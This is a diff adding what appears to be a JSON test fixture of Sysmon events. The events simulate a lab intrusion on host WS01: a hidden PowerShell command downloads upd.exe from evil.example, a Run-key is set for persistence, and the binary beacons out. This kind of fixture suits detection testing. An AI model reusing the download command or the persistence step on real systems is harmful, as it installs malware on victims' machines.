@@ -1,0 +1,198 @@
+[
+  {
+    "timestamp": "2026-12-15T03:00:00.250+0000",
+    "agent": {"id": "001", "name": "WS01"},
+    "decoder": {"name": "windows_eventchannel"},
+    "location": "EventChannel",
+    "data": {"win": {
+      "system": {"providerName": "Microsoft-Windows-Sysmon", "eventID": "1", "eventRecordID": "1001",
+                 "channel": "Microsoft-Windows-Sysmon/Operational", "computer": "WS01.lab.local",
+                 "systemTime": "2026-12-15T03:00:00.1000000Z"},
+      "eventdata": {"utcTime": "2026-12-15 03:00:00.100",
+                    "processGuid": "{a1a1a1a1-0001-0000-0000-000000000001}", "processId": "4242",
+                    "image": "C:\\\\Windows\\\\System32\\\\WindowsPowerShell\\\\v1.0\\\\powershell.exe",
+                    "commandLine": "powershell.exe -nop -w hidden -c \\\"iwr http://evil.example/upd.exe -OutFile $env:APPDATA\\\\upd.exe\\\"",
+                    "user": "LAB\\\\alice", "logonId": "0x5a3c1",
+                    "hashes": "SHA256=AAAA000000000000000000000000000000000000000000000000000000000001",
+                    "parentProcessGuid": "{e0e0e0e0-0001-0000-0000-000000000001}", "parentProcessId": "3100",
+                    "parentImage": "C:\\\\Windows\\\\explorer.exe", "parentCommandLine": "C:\\\\Windows\\\\Explorer.EXE"}
+    }}
+  },
+  {
+    "timestamp": "2026-12-15T03:00:01.200+0000",
+    "agent": {"id": "001", "name": "WS01"},
+    "decoder": {"name": "windows_eventchannel"},
+    "location": "EventChannel",
+    "data": {"win": {
+      "system": {"providerName": "Microsoft-Windows-Sysmon", "eventID": "22", "eventRecordID": "1002",
+                 "channel": "Microsoft-Windows-Sysmon/Operational", "computer": "WS01.lab.local",
+                 "systemTime": "2026-12-15T03:00:01.0000000Z"},
+      "eventdata": {"utcTime": "2026-12-15 03:00:01.000",
+                    "processGuid": "{a1a1a1a1-0001-0000-0000-000000000001}", "processId": "4242",
+                    "image": "C:\\\\Windows\\\\System32\\\\WindowsPowerShell\\\\v1.0\\\\powershell.exe",
+                    "queryName": "evil.example", "queryStatus": "0",
+                    "queryResults": "::ffff:203.0.113.5;"}
+    }}
+  },
+  {
+    "timestamp": "2026-12-15T03:00:01.700+0000",
+    "agent": {"id": "001", "name": "WS01"},
+    "decoder": {"name": "windows_eventchannel"},
+    "location": "EventChannel",
+    "data": {"win": {
+      "system": {"providerName": "Microsoft-Windows-Sysmon", "eventID": "3", "eventRecordID": "1003",
+                 "channel": "Microsoft-Windows-Sysmon/Operational", "computer": "WS01.lab.local",
+                 "systemTime": "2026-12-15T03:00:01.5000000Z"},
+      "eventdata": {"utcTime": "2026-12-15 03:00:01.500",
+                    "processGuid": "{a1a1a1a1-0001-0000-0000-000000000001}", "processId": "4242",
+                    "image": "C:\\\\Windows\\\\System32\\\\WindowsPowerShell\\\\v1.0\\\\powershell.exe",
+                    "protocol": "tcp", "sourceIp": "10.0.0.21", "sourcePort": "50100",
+                    "destinationIp": "203.0.113.5", "destinationPort": "443"}
+    }}
+  },
+  {
+    "timestamp": "2026-12-15T03:00:02.300+0000",
+    "agent": {"id": "001", "name": "WS01"},
+    "decoder": {"name": "windows_eventchannel"},
+    "location": "EventChannel",
+    "data": {"win": {
+      "system": {"providerName": "Microsoft-Windows-Sysmon", "eventID": "11", "eventRecordID": "1004",
+                 "channel": "Microsoft-Windows-Sysmon/Operational", "computer": "WS01.lab.local",
+                 "systemTime": "2026-12-15T03:00:02.0000000Z"},
+      "eventdata": {"utcTime": "2026-12-15 03:00:02.000",
+                    "processGuid": "{a1a1a1a1-0001-0000-0000-000000000001}", "processId": "4242",
+                    "image": "C:\\\\Windows\\\\System32\\\\WindowsPowerShell\\\\v1.0\\\\powershell.exe",
+                    "targetFilename": "C:\\\\Users\\\\alice\\\\AppData\\\\Roaming\\\\upd.exe"}
+    }}
+  },
+  {
+    "timestamp": "2026-12-15T03:00:03.300+0000",
+    "agent": {"id": "001", "name": "WS01"},
+    "decoder": {"name": "windows_eventchannel"},
+    "location": "EventChannel",
+    "data": {"win": {
+      "system": {"providerName": "Microsoft-Windows-Sysmon", "eventID": "13", "eventRecordID": "1005",
+                 "channel": "Microsoft-Windows-Sysmon/Operational", "computer": "WS01.lab.local",
+                 "systemTime": "2026-12-15T03:00:03.0000000Z"},
+      "eventdata": {"utcTime": "2026-12-15 03:00:03.000", "eventType": "SetValue",
+                    "processGuid": "{a1a1a1a1-0001-0000-0000-000000000001}", "processId": "4242",
+                    "image": "C:\\\\Windows\\\\System32\\\\WindowsPowerShell\\\\v1.0\\\\powershell.exe",
+                    "targetObject": "HKU\\\\S-1-5-21-1000\\\\Software\\\\Microsoft\\\\Windows\\\\CurrentVersion\\\\Run\\\\Updater",
+                    "details": "C:\\\\Users\\\\alice\\\\AppData\\\\Roaming\\\\upd.exe"}
+    }}
+  },
+  {
+    "timestamp": "2026-12-15T03:01:00.300+0000",
+    "agent": {"id": "001", "name": "WS01"},
+    "decoder": {"name": "windows_eventchannel"},
+    "location": "EventChannel",
+    "data": {"win": {
+      "system": {"providerName": "Microsoft-Windows-Sysmon", "eventID": "3", "eventRecordID": "1010",
+                 "channel": "Microsoft-Windows-Sysmon/Operational", "computer": "WS01.lab.local",
+                 "systemTime": "2026-12-15T03:01:00.0000000Z"},
+      "eventdata": {"utcTime": "2026-12-15 03:01:00.000",
+                    "processGuid": "{5e5e5e5e-0001-0000-0000-000000000001}", "processId": "1200",
+                    "image": "C:\\\\Windows\\\\System32\\\\svchost.exe",
+                    "protocol": "tcp", "sourceIp": "10.0.0.21", "sourcePort": "50200",
+                    "destinationIp": "13.107.4.50", "destinationPort": "443"}
+    }}
+  },
+  {
+    "timestamp": "2026-12-15T03:02:00.300+0000",
+    "agent": {"id": "001", "name": "WS01"},
+    "decoder": {"name": "windows_eventchannel"},
+    "location": "EventChannel",
+    "data": {"win": {
+      "system": {"providerName": "Microsoft-Windows-Sysmon", "eventID": "1", "eventRecordID": "1009",
+                 "channel": "Microsoft-Windows-Sysmon/Operational", "computer": "WS01.lab.local",
+                 "systemTime": "2026-12-15T03:02:00.0000000Z"},
+      "eventdata": {"utcTime": "2026-12-15 03:02:00.000",
+                    "processGuid": "{a0a0a0a0-0009-0000-0000-000000000001}", "processId": "5100",
+                    "image": "C:\\\\Windows\\\\System32\\\\notepad.exe",
+                    "commandLine": "\\\"C:\\\\Windows\\\\System32\\\\notepad.exe\\\"",
+                    "user": "LAB\\\\alice", "logonId": "0x5a3c1",
+                    "parentProcessGuid": "{e0e0e0e0-0001-0000-0000-000000000001}", "parentProcessId": "3100",
+                    "parentImage": "C:\\\\Windows\\\\explorer.exe", "parentCommandLine": "C:\\\\Windows\\\\Explorer.EXE"}
+    }}
+  },
+  {
+    "timestamp": "2026-12-15T03:05:00.300+0000",
+    "agent": {"id": "001", "name": "WS01"},
+    "decoder": {"name": "windows_eventchannel"},
+    "location": "EventChannel",
+    "data": {"win": {
+      "system": {"providerName": "Microsoft-Windows-Sysmon", "eventID": "1", "eventRecordID": "1006",
+                 "channel": "Microsoft-Windows-Sysmon/Operational", "computer": "WS01.lab.local",
+                 "systemTime": "2026-12-15T03:05:00.0000000Z"},
+      "eventdata": {"utcTime": "2026-12-15 03:05:00.000",
+                    "processGuid": "{b2b2b2b2-0001-0000-0000-000000000001}", "processId": "6000",
+                    "image": "C:\\\\Users\\\\alice\\\\AppData\\\\Roaming\\\\upd.exe",
+                    "commandLine": "\\\"C:\\\\Users\\\\alice\\\\AppData\\\\Roaming\\\\upd.exe\\\"",
+                    "user": "LAB\\\\alice", "logonId": "0x5a3c1",
+                    "parentProcessGuid": "{e0e0e0e0-0001-0000-0000-000000000001}", "parentProcessId": "3100",
+                    "parentImage": "C:\\\\Windows\\\\explorer.exe", "parentCommandLine": "C:\\\\Windows\\\\Explorer.EXE"}
+    }}
+  },
+  {
+    "timestamp": "2026-12-15T03:05:01.300+0000",
+    "agent": {"id": "001", "name": "WS01"},
+    "decoder": {"name": "windows_eventchannel"},
+    "location": "EventChannel",
+    "data": {"win": {
+      "system": {"providerName": "Microsoft-Windows-Sysmon", "eventID": "3", "eventRecordID": "1007",
+                 "channel": "Microsoft-Windows-Sysmon/Operational", "computer": "WS01.lab.local",
+                 "systemTime": "2026-12-15T03:05:01.0000000Z"},
+      "eventdata": {"utcTime": "2026-12-15 03:05:01.000",
+                    "processGuid": "{b2b2b2b2-0001-0000-0000-000000000001}", "processId": "6000",
+                    "image": "C:\\\\Users\\\\alice\\\\AppData\\\\Roaming\\\\upd.exe",
+                    "protocol": "tcp", "sourceIp": "10.0.0.21", "sourcePort": "50300",
+                    "destinationIp": "203.0.113.5", "destinationPort": "8080"}
+    }}
+  },
+  {
+    "timestamp": "2026-12-15T03:05:31.300+0000",
+    "agent": {"id": "001", "name": "WS01"},
+    "decoder": {"name": "windows_eventchannel"},
+    "location": "EventChannel",
+    "data": {"win": {
+      "system": {"providerName": "Microsoft-Windows-Sysmon", "eventID": "3", "eventRecordID": "1008",
+                 "channel": "Microsoft-Windows-Sysmon/Operational", "computer": "WS01.lab.local",
+                 "systemTime": "2026-12-15T03:05:31.0000000Z"},
+      "eventdata": {"utcTime": "2026-12-15 03:05:31.000",
+                    "processGuid": "{b2b2b2b2-0001-0000-0000-000000000001}", "processId": "6000",
+                    "image": "C:\\\\Users\\\\alice\\\\AppData\\\\Roaming\\\\upd.exe",
+                    "protocol": "tcp", "sourceIp": "10.0.0.21", "sourcePort": "50301",
+                    "destinationIp": "203.0.113.5", "destinationPort": "8080"}
+    }}
+  },
+  {
+    "timestamp": "2026-12-17T04:00:00.300+0000",
+    "agent": {"id": "001", "name": "WS01"},
+    "decoder": {"name": "windows_eventchannel"},
+    "location": "EventChannel",
+    "data": {"win": {
+      "system": {"providerName": "Microsoft-Windows-Sysmon", "eventID": "3", "eventRecordID": "1011",
+                 "channel": "Microsoft-Windows-Sysmon/Operational", "computer": "WS01.lab.local",
+                 "systemTime": "2026-12-17T04:00:00.0000000Z"},
+      "eventdata": {"utcTime": "2026-12-17 04:00:00.000",
+                    "processGuid": "{b2b2b2b2-0001-0000-0000-000000000001}", "processId": "6000",
+                    "image": "C:\\\\Users\\\\alice\\\\AppData\\\\Roaming\\\\upd.exe",
+                    "protocol": "tcp", "sourceIp": "10.0.0.21", "sourcePort": "50400",
+                    "destinationIp": "198.51.100.7", "destinationPort": "443"}
+    }}
+  },
+  {
+    "timestamp": "2026-12-15T03:10:00.300+0000",
+    "agent": {"id": "001", "name": "WS01"},
+    "decoder": {"name": "windows_eventchannel"},
+    "location": "EventChannel",
+    "data": {"win": {
+      "system": {"providerName": "Microsoft-Windows-Sysmon", "eventID": "5", "eventRecordID": "1012",
+                 "channel": "Microsoft-Windows-Sysmon/Operational", "computer": "WS01.lab.local",
+                 "systemTime": "2026-12-15T03:10:00.0000000Z"},
+      "eventdata": {"utcTime": "2026-12-15 03:10:00.000",
+                    "processGuid": "{a1a1a1a1-0001-0000-0000-000000000001}", "processId": "4242",
+                    "image": "C:\\\\Windows\\\\System32\\\\WindowsPowerShell\\\\v1.0\\\\powershell.exe"}
+    }}
+  }
+]
